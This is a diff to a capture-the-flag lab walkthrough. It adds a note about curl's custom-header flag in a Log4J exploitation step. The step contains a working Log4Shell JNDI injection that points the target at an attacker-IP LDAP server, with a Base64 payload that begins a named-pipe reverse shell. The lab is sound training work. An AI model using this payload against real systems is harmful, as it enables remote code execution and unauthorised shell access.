@@ -51,7 +51,7 @@ Your Bad LDAP server should now be running on your Kali machine like below
 
 ![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Bad-LDAP.JPG?raw=true)
 
-You can now trigger the exploit by running this following command on Kali:
+You can now trigger the exploit by running this following command on Kali (the -H command puts in a custom header of your choosing):
 
 `curl target-ip-address:8080 -H 'X-Api-Version: ${jndi:ldap://attacker-ip:1389/Basic/Command/Base64/bWtub2QgL3RtcC9iYWNrcGlwZSBw}'`
 
